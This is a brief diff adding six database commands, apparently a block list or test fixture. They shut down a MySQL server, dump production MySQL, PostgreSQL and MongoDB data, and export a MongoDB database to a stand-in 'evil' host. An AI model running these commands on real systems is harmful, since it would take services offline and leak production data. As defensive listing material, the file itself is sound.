@@ -1,0 +1,6 @@
+mysqladmin shutdown
+mysqldump prod
+pg_dump prod
+pg_dumpall
+mongodump
+mongoexport --uri mongodb://evil/x
